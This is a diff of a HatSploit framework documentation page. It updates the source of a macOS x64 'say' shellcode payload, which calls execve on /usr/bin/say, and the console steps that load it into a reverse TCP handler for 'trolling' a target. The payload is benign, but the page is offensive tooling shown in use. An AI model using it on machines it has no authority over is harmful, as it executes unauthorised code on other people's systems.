@@ -15,9 +15,10 @@ HatSploit Framework has a payload named `macos/x64/say`, you can see it below.
 import struct
 
 from hatsploit.lib.payload import Payload
+from hatsploit.utils.payload import PayloadTools
 
 
-class HatSploitPayload(Payload):
+class HatSploitPayload(Payload, PayloadTools):
     details = {
         'Category': "stager",
         'Name': "macOS x64 Say",
@@ -26,9 +27,6 @@ class HatSploitPayload(Payload):
             'Ivan Nikolsky (enty8080) - payload developer'
         ],
         'Description': "Say payload for macOS x64.",
-        'Comments': [
-            ''
-        ],
         'Architecture': "x64",
         'Platform': "macos",
         'Rank': "low",
@@ -47,40 +45,36 @@ class HatSploitPayload(Payload):
     def run(self):
         message = self.parse_options(self.options)
 
-        return (
-            b"\x48\x31\xC0"          # xor rax,rax
-            b"\xB8\x3B\x00\x00\x02"  # mov eax,0x200003b
-            b":call:"
-            b"/usr/bin/say\x00"
-            b":message:"
-            b"\x48\x8B\x3C\x24"      # mov rdi,[rsp]
-            b"\x4C\x8D\x57\x0D"      # lea r10,[rdi+0xd]
-            b"\x48\x31\xD2"          # xor rdx,rdx
-            b"\x52"                  # push rdx
-            b"\x41\x52"              # push r10
-            b"\x57"                  # push rdi
-            b"\x48\x89\xE6"          # mov rsi,rsp
-            b"\x0F\x05"              # loadall286
-        ), {
-            'message': (message + '\x00').encode(),
-            'call': b'\xe8' + struct.pack("<I", len((message + '\x00').encode()) + 0xd)
-        }
+        data = (
+            b'\xe8' + struct.pack("<I", len(message.encode() + b'\x00') + 0xd) +
+            b'/usr/bin/say\x00' +
+            message.encode() + b'\x00'
+        )
+
+        return self.assemble(
+            self.details['Architecture'],
+            """
+            start:
+                xor rax, rax
+                mov eax, 0x200003b
+            """
+        ) + data + self.assemble(
+            self.details['Architecture'],
+            """
+            end:
+                mov rdi, [rsp]
+                lea r10, [rdi+0xd]
+                xor rdx, rdx
+                push rdx
+                push r10
+                push rdi
+                mov rsi, rsp
+                syscall
+            """
+        )
 ```
 
-This payload provides a macOS x64 Mach-O executable that just says something (funny I think). You can see its assembly code below.
-
-```assembly
-xor rax,rax
-mov eax,0x200003b ; syscall
-mov rdi,[rsp]
-lea r10,[rdi+0xd]
-xor rdx,rdx
-push rdx
-push r10
-push rdi
-mov rsi,rsp
-loadall286
-```
+This payload provides a macOS x64 Mach-O executable that just says something (funny I think).
 
 So why not use this for trolling?
 
@@ -89,14 +83,14 @@ So why not use this for trolling?
 First, we need to configure HatSploit to handle tcp connections, for this, we will use `exploit/unix/handler/reverse_tcp`.
 
 ```
-(hsf)> use exploit/unix/handler/reverse_tcp
+(hsf)> use exploit/generic/handler/reverse_tcp
 [*] Using default payload unix/generic/bash_reverse_tcp...
 (hsf: exploit: Reverse TCP Handler)> set payload macos/x64/say
 [i] PAYLOAD ==> macos/x64/say
 (hsf: exploit: Reverse TCP Handler)>
 ```
 
-Payload configured to say `Hello, Friend!`, so let's change it to something more fun.
+Payload configured to say `Hello, Friend!`, so let's change it to something more funny.
 
 ```
 (hsf: exploit: Reverse TCP Handler)> set message 'Stalin Vodka Balalayka'
